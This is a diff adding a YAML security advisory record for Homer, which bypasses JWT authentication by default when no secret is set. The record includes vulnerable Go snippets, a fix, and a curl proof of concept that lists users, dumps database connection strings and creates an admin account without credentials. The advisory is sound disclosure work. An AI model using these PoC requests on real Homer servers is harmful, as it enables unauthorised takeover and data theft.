@@ -1,0 +1,116 @@
+advisory_id: GHSA-rqcc-94gv-wjm9
+datasource_id: github_osv/GHSA-rqcc-94gv-wjm9
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-rqcc-94gv-wjm9/GHSA-rqcc-94gv-wjm9.json
+aliases:
+  - CVE-2026-62253
+summary: |
+  Homer: Complete Authentication Bypass When coordinator.jwt.secret Is Empty (Default)
+  ### Summary
+  Both JWT middleware functions (`JWTMiddleware` and `JWTMiddlewareV4`) immediately return `next(c)` when `jwtSecret == ""`. The JWT secret defaults to an empty string. On a default installation, all protected API endpoints under `/api/v1`, `/api/v3`, and `/api/v4` are completely unauthenticated.
+
+  ### Details
+  **`coordinator/handlers/auth.go` lines 298-304:**
+  ```go
+  func (h *Auth) JWTMiddleware() echo.MiddlewareFunc {
+      return func(next echo.HandlerFunc) echo.HandlerFunc {
+          return func(c echo.Context) error {
+              if h.jwtSecret == "" {
+                  return next(c)  // bypass — no validation performed
+              }
+  ```
+
+  **`coordinator/handlers/auth_v4_helpers.go` lines 177-182:**
+  ```go
+  func (h *Auth) JWTMiddlewareV4() echo.MiddlewareFunc {
+      return func(next echo.HandlerFunc) echo.HandlerFunc {
+          return func(c echo.Context) error {
+              if h.jwtSecret == "" {
+                  return next(c)  // same bypass
+  ```
+
+  **`coordinator/coordinator.go` lines 315-317:**
+  ```go
+  if c.config.JWT.Secret != "" {
+      protected.Use(authHandler.JWTMiddleware())  // middleware not even registered when secret is empty
+  }
+  ```
+
+  **`config/config.go` line 845:** `Secret` field struct tag has `default:""`.
+  The example config ships a placeholder value, but the Go struct default (used when no config is provided) is empty.
+
+  ### PoC
+  ```bash
+  # On a default Homer installation (no JWT secret configured), all protected routes are open:
+  curl http://<homer-host>/api/v3/users
+  # Returns full user list with no credentials
+
+  curl http://<homer-host>/api/v3/databases
+  # Returns all database connection strings
+
+  curl -X POST http://<homer-host>/api/v3/users \
+    -H 'Content-Type: application/json' \
+    -d '{"username":"attacker","password":"pw","partid":10,"usergroup":"admin"}'
+  # Creates a new admin user with no credentials
+  ```
+
+  ### Impact
+  Missing Authentication for Critical Function (CWE-306). On a default Homer installation with no JWT secret configured, every admin API endpoint is completely unauthenticated. Attackers can read/write all configuration, users, database connections, and stored VoIP call data.
+
+  ### Fix
+  Fail closed: if `JWT.Secret` is empty at startup, abort with a fatal error requiring the operator to set a strong secret. Remove the empty-string shortcircuit from both middleware functions:
+  ```go
+  if h.jwtSecret == "" {
+      log.Fatal("coordinator.jwt.secret must be set to a non-empty value")
+  }
+  ```
+
+  If possible, please apply for a CVE number when posting.
+impacted_packages:
+  - purl: pkg:github/sipcapture/homer
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/sipcapture/homer
+        commit: 5e90809657c9df321db191a69c6050f873f5646b
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '9.8'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-rqcc-94gv-wjm9/GHSA-rqcc-94gv-wjm9.json
+  - score: CRITICAL
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-306
+references:
+  - url: https://github.com/sipcapture/homer
+    reference_type:
+    reference_id:
+  - url: https://github.com/sipcapture/homer/commit/5e90809657c9df321db191a69c6050f873f5646b
+    reference_type:
+    reference_id:
+  - url: https://github.com/sipcapture/homer/pull/839
+    reference_type:
+    reference_id:
+  - url: https://github.com/sipcapture/homer/security/advisories/GHSA-rqcc-94gv-wjm9
+    reference_type:
+    reference_id:
+  - url: https://github.com/sipcapture/homer/releases/tag/11.0.283
+    reference_type: other
+    reference_id: 11.0.283
+exploits: []
+status: Published
+date_published: '2026-10-07 16:11:58+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '8.8'
+  risk_score: '4.4'
